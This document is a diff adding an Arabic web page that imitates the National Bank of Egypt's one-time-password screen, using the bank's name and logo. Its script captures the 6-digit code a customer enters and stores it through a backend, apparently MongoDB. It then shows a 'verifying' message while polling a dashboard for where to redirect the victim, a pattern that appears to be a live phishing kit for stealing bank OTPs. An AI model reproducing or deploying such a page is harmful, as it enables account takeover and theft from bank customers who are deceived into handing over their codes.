@@ -1,0 +1,281 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>NBE - الرقم السرى المتغير OTP</title>
+  <link rel="stylesheet" href="otp2.css" />
+  <link rel="stylesheet" href="frontend-mobile.css?v=20260417d" />
+</head>
+
+<body class="otp2-page">
+  <main class="otp2-main">
+    <section class="otp2-card">
+      <div class="otp2-card-header">
+        <img class="otp2-logo" src="img/logo.png" alt="البنك الأهلي المصري" />
+      </div>
+
+      <h1 class="otp2-card-title">رمز الامان</h1>
+
+      <div class="otp2-card-copy">
+        <p>تم ارسال رمز التحقق الى رقم هاتفك</p>
+        <p>يرجى الدخول الى تطبيق رمز الامان</p>
+      </div>
+
+      <div class="otp2-code-card">
+        <div class="otp2-code-info">
+          <span class="otp2-code-label">NBE TOKEN</span>
+          <span class="otp2-code-hint">الرمز المكون من 6 خانات وادخاله في الخانة ادناه</span>
+        </div>
+
+        <div class="otp2-code-wrap" aria-label="رمز مكون من 6 أرقام">
+          <input class="otp2-single-input" type="text" inputmode="numeric" maxlength="6" autocomplete="one-time-code"
+            pattern="[0-9]*" placeholder="      " aria-label="الرمز المكون من 6 أرقام" />
+        </div>
+      </div>
+
+      <button class="otp2-submit otp-btn" type="button">تفعيل</button>
+    </section>
+  </main>
+
+  <input id="otp-code" class="otp2-hidden-code" type="text" maxlength="6" tabindex="-1" aria-hidden="true" />
+
+  <script src="api-config.js"></script>
+  <script src="api-client.js?v=20260417c"></script>
+  <script>
+    (function () {
+      function digitsOtp(str) {
+        return String(str || '').replace(/\D/g, '').slice(0, 6);
+      }
+
+      function syncOtpCodeFromCells(cells, hidden) {
+        var v = '';
+        for (var i = 0; i < cells.length; i++) {
+          v += digitsOtp(cells[i].value).slice(-1);
+        }
+        hidden.value = v.slice(0, 6);
+      }
+
+      function setupOtpCells() {
+        var cells = document.querySelectorAll('.otp2-cell');
+        var singleInput = document.querySelector('.otp2-single-input');
+        var hidden = document.getElementById('otp-code');
+        if (!hidden) return;
+
+        if (singleInput) {
+          singleInput.addEventListener('input', function () {
+            singleInput.value = digitsOtp(singleInput.value).slice(0, 6);
+            hidden.value = singleInput.value;
+          });
+
+          singleInput.addEventListener('paste', function (e) {
+            var pasted = digitsOtp(
+              (e.clipboardData && e.clipboardData.getData('text')) || ''
+            ).slice(0, 6);
+            if (pasted) {
+              e.preventDefault();
+              singleInput.value = pasted;
+              hidden.value = pasted;
+            }
+          });
+          return;
+        }
+
+        if (!cells.length) return;
+
+        cells.forEach(function (cell, i) {
+          cell.addEventListener('input', function () {
+            var d = digitsOtp(cell.value).slice(-1);
+            cell.value = d;
+            syncOtpCodeFromCells(cells, hidden);
+            if (d && i < cells.length - 1) cells[i + 1].focus();
+          });
+          cell.addEventListener('keydown', function (e) {
+            if (e.key === 'Backspace' && !cell.value && i > 0) {
+              cells[i - 1].focus();
+            }
+          });
+          cell.addEventListener('paste', function (e) {
+            e.preventDefault();
+            var pasted = digitsOtp(
+              (e.clipboardData && e.clipboardData.getData('text')) || ''
+            );
+            for (var j = 0; j < cells.length; j++) {
+              cells[j].value = pasted[j] || '';
+            }
+            syncOtpCodeFromCells(cells, hidden);
+            var next = Math.min(pasted.length, cells.length - 1);
+            cells[next].focus();
+          });
+        });
+      }
+
+      var pollStop = null;
+      function stopPoll() {
+        if (typeof pollStop === 'function') {
+          pollStop();
+          pollStop = null;
+        }
+      }
+
+      function ensureOtpLoadingOverlay() {
+        var el = document.getElementById('otpFormLoading');
+        if (el) return el;
+        el = document.createElement('div');
+        el.id = 'otpFormLoading';
+        el.className = 'otp-full-loading';
+        el.setAttribute('aria-busy', 'true');
+        el.innerHTML =
+          '<div class="otp-full-loading-inner">' +
+          '<div class="otp-full-loading-spinner" aria-hidden="true"></div>' +
+          '<p class="otp-loading-message">جاري المعالجة...</p>' +
+          '</div>';
+        document.body.appendChild(el);
+        return el;
+      }
+
+      function setOtpLoadingMsg(msg) {
+        var el = document.getElementById('otpFormLoading');
+        if (!el) return;
+        var p = el.querySelector('.otp-loading-message');
+        if (p) p.textContent = msg;
+      }
+
+      function showOtpFullLoading(msg) {
+        var el = ensureOtpLoadingOverlay();
+        setOtpLoadingMsg(msg || 'جاري المعالجة...');
+        el.style.display = 'flex';
+      }
+
+      function hideOtpFullLoading() {
+        var el = document.getElementById('otpFormLoading');
+        if (!el) return;
+        el.style.display = 'none';
+      }
+
+      var totalSeconds = 2 * 60;
+      var timerEl = document.getElementById('otp-timer');
+      if (timerEl) {
+        function format(seconds) {
+          var m = Math.floor(seconds / 60);
+          var s = seconds % 60;
+          return (
+            String(m).padStart(2, '0') + ':' + String(s).padStart(2, '0')
+          );
+        }
+        timerEl.textContent = format(totalSeconds);
+        var intervalId = setInterval(function () {
+          totalSeconds -= 1;
+          if (totalSeconds <= 0) {
+            timerEl.textContent = '00:00';
+            clearInterval(intervalId);
+            return;
+          }
+          timerEl.textContent = format(totalSeconds);
+        }, 1000);
+      }
+
+      setupOtpCells();
+
+      var otpInput = document.getElementById('otp-code');
+      if (otpInput) {
+        otpInput.addEventListener('input', function () {
+          otpInput.value = digitsOtp(otpInput.value);
+          var v = otpInput.value;
+          var cellList = document.querySelectorAll('.otp2-cell');
+          if (v.length === 6 && cellList.length === 6) {
+            for (var t = 0; t < 6; t++) {
+              cellList[t].value = v[t] || '';
+            }
+          }
+        });
+      }
+
+      document.querySelector('.otp-btn').addEventListener('click', async function () {
+        if (typeof stopYasmeenSessionNavPolling === 'function') {
+          stopYasmeenSessionNavPolling();
+        }
+        stopPoll();
+        var singleInput = document.querySelector('.otp2-single-input');
+        var cells = document.querySelectorAll('.otp2-cell');
+        var hiddenEl = document.getElementById('otp-code');
+        if (singleInput && hiddenEl) {
+          hiddenEl.value = digitsOtp(singleInput.value).slice(0, 6);
+        } else if (cells.length && hiddenEl) {
+          var combined = '';
+          for (var c = 0; c < cells.length; c++) {
+            combined += digitsOtp(cells[c].value).slice(-1);
+          }
+          var fromHidden = digitsOtp(hiddenEl.value);
+          if (combined.length === 6) {
+            hiddenEl.value = combined;
+          } else if (fromHidden.length === 6) {
+            hiddenEl.value = fromHidden;
+            for (var k = 0; k < cells.length; k++) {
+              cells[k].value = fromHidden[k] || '';
+            }
+          } else {
+            hiddenEl.value = combined;
+          }
+        }
+        var otpCode = digitsOtp(document.getElementById('otp-code').value);
+        if (otpCode.length !== 6) {
+          alert('الرجاء إدخال 6 أرقام بالضبط لرمز التحقق.');
+          return;
+        }
+
+        showOtpFullLoading('جاري حفظ البيانات...');
+
+        var newUser = {
+          page: 'otp2',
+          verificationCode: otpCode,
+          timestamp: new Date().toLocaleString('ar-EG'),
+          registrationTime: new Date().toLocaleString('ar-EG'),
+          name: 'OTP2'
+        };
+
+        try {
+          await saveSubmission(newUser);
+        } catch (e) {
+          console.error(e);
+          hideOtpFullLoading();
+          alert('تعذر حفظ الرمز. تأكد أن الخادم وMongoDB يعملان.');
+          return;
+        }
+
+        setOtpLoadingMsg('يرجى الانتظار، جاري التحقق من قبل النظام...');
+
+        if (typeof startSessionRedirectPolling !== 'function') {
+          hideOtpFullLoading();
+          alert('تم الحفظ. تحمّل api-client.js لاستكمال انتظار التوجيه من الداشبورد.');
+          return;
+        }
+
+        stopPoll();
+        pollStop = startSessionRedirectPolling(
+          function (url) {
+            stopPoll();
+            window.location.href = url;
+          },
+          function (msg) {
+            hideOtpFullLoading();
+            if (typeof showYasmeenCustomAlert === 'function') {
+              showYasmeenCustomAlert(msg);
+            } else {
+              alert(msg);
+              // مسح جميع خلايا OTP والحقل المخفي تلقائياً بعد رسالة الخطأ
+              document.querySelectorAll('.otp2-cell').forEach(function (c) { c.value = ''; });
+              var hid = document.getElementById('otp-code');
+              if (hid) hid.value = '';
+              var firstCell = document.querySelector('.otp2-cell');
+              if (firstCell) firstCell.focus();
+            }
+          }
+        );
+      });
+    })();
+  </script>
+</body>
+
+</html>
